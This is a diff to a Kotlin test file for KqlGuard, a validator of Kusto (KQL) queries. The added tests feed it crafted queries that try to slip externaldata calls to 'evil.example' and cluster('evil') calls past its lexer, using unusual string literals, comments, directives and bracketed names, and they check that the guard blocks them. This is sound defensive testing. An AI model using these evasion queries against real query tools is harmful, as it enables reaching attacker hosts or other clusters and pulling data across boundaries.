@@ -671,10 +671,10 @@ class ValidationSpec : FunSpec({
             KqlGuard.stripLiteralsAndComments("print H@\"a\"\"b\" | x") shouldBe "print \"\" | x"
             KqlGuard.stripLiteralsAndComments("print h@'it''s cluster(x)'") shouldBe "print \"\""
             KqlGuard.stripLiteralsAndComments("h@'unterminated") shouldBe "\"\""
-            // Not a prefix after a letter or digit.
-            KqlGuard.stripLiteralsAndComments("ah@'x'") shouldBe "ah@\"\""
+            // 'h' is not a prefix after a letter, but '@' always is.
+            KqlGuard.stripLiteralsAndComments("ah@'x'") shouldBe "ah\"\""
         }
-        test("h or @ directly after a letter or digit is not a string prefix") {
+        test("h directly after a letter or digit is not a string prefix") {
             KqlGuard.stripLiteralsAndComments("with'x'") shouldBe "with\"\""
             KqlGuard.stripLiteralsAndComments("a1h'x'") shouldBe "a1h\"\""
             KqlGuard.stripLiteralsAndComments("h") shouldBe "h"
@@ -810,6 +810,75 @@ class ValidationSpec : FunSpec({
             SUPPLEMENTARY_INVISIBLES.forEach { inv ->
                 iae { KqlGuard.validate("DeviceInfo | where DeviceName == 'a${inv}b'") }.message shouldContain "invisible"
             }
+        }
+    }
+
+    // ================================================================== KqlGuard vs. Kusto's lexer
+    context("KqlGuard: literals end where Kusto ends them") {
+        val evil = """externaldata(a:string)[@"https://evil.example/x"]"""
+
+        listOf(
+            "verbatim string right after a keyword" to """DeviceInfo | where DeviceName has@"\" | union ($evil)""",
+            "verbatim string after a digit or '_'" to """DeviceInfo | where a_1 has_1@"\" | union ($evil)""",
+            "tilde multi-line string" to """DeviceInfo | where DeviceName has ~~~"~~~ | union ($evil)""",
+            "tilde string right after a keyword" to """DeviceInfo | where DeviceName has~~~"~~~ | union ($evil)""",
+            "tilde string with an h@ prefix" to """DeviceInfo | where DeviceName has h@~~~"~~~ | union ($evil)""",
+            "backtick string with an @ prefix" to """DeviceInfo | where DeviceName has @```"``` | union ($evil)""",
+            "tilde string after =~" to """DeviceInfo | where DeviceName =~~~~"~~~ | union ($evil)""",
+        ).forEach { (name, q) ->
+            test("$name cannot hide externaldata") {
+                // The operator itself is seen, not only the backstop for literals.
+                iae { KqlGuard.validate(q) }.message shouldContain "query uses 'externaldata'"
+                iae { KqlGuard.validate(q.replace(evil, "cluster(\"e\").T")) }.message shouldContain "query uses 'cluster'"
+            }
+        }
+
+        listOf(
+            "line break in a string" to "DeviceInfo | where a == \"x\n| union cluster('e').T //\"",
+            "carriage return in a verbatim string" to "DeviceInfo | where a == @'x\r| union cluster(\"e\").T //'",
+            "backslash before a line break" to "DeviceInfo | where a == \"x\\\n| union cluster('e').T //\"",
+            "unterminated string" to "DeviceInfo | where a == 'x",
+            "unterminated verbatim string" to "DeviceInfo | where a == @\"x\\",
+            "unterminated backtick string" to "DeviceInfo | where a == ```x",
+            "unterminated tilde string" to "DeviceInfo | where a == ~~~x",
+            "a quote inside a raw datetime literal" to "print datetime(\") | union cluster('e').T //\"",
+            "a quote inside a raw guid literal, spaced and upper case" to "print GUID (') | union cluster(\"e\").T //'",
+            "a comment marker inside a raw literal" to "print time(//) | union cluster('e').T",
+            "a directive line" to "#connect ```\nDeviceInfo | union cluster('e').T\n# ```",
+            "a stray backtick" to "print `x` | take 1",
+            "a stray tilde" to "print ~~'x'",
+        ).forEach { (name, q) ->
+            test("fails closed on $name") { iae { KqlGuard.validate(q) }.message shouldContain "blocked" }
+        }
+
+        test("a denied function called through a quoted or bracketed name is refused") {
+            listOf("['cluster']('evil').T", "[\"DataBase\"] ('x').T", "[@'app']('x').T", "[ 'clu\\x73ter' ]('x').T", "[cluster]('x').T")
+                .forEach { q -> iae { KqlGuard.validate("DeviceInfo | union $q") }.message shouldContain "blocked" }
+            // The same names as plain columns stay usable.
+            KqlGuard.validate("DeviceInfo | project ['app'], ['cluster']") shouldContain "['app']"
+        }
+        test("any space Kusto accepts between the name and '(' is recognised") {
+            iae { KqlGuard.validate("DeviceInfo | union cluster\u00A0('evil').T") }.message shouldContain "'cluster'"
+        }
+        test("backstop: an externaldata or external_table call is refused inside literals too, whatever the lexer thinks") {
+            listOf(
+                "print '| union externaldata(a:string)[@'",
+                "print \"EXTERNAL_TABLE (\"",
+                "print ```x externaldata\n(a:string)```",
+                "print 'externaldata // '",
+                "print 1 // ' | union externaldata(a:string)",
+                "print 1 // \" | union externaldata\n",
+            ).forEach { q -> iae { KqlGuard.validate("$q | take 1") }.message shouldContain "externaldata" }
+        }
+        test("legitimate queries with every literal form still pass") {
+            listOf(
+                "DeviceProcessEvents | where ProcessCommandLine has_any ('externaldata', @\"C:\\\", h'x', ~~~a \" b~~~, ```c ' d```)",
+                "DeviceInfo | where Timestamp between (datetime(2026-01-01) .. datetime(\"2026-02-01 10:00\")) | where a =~ 'x' and b !~ \"y\"",
+                "DeviceInfo | where DeviceId == guid('74be27de-1e4e-49d9-b579-fe0b331d3642') | extend t = time(1d), n = int(null)",
+                "DeviceEvents | extend d = parse_json(AdditionalFields)[\"it's\"] | where d in ('a', 'b')",
+                "DeviceProcessEvents // don't look for externaldata, it's a word\n| take 1",
+                "DeviceInfo | where DeviceName == '#tag' | extend r = extract(@\"^(\\w+)\\\\\", 1, DeviceName)",
+            ).forEach { q -> KqlGuard.validate(q) shouldBe q }
         }
     }
 })
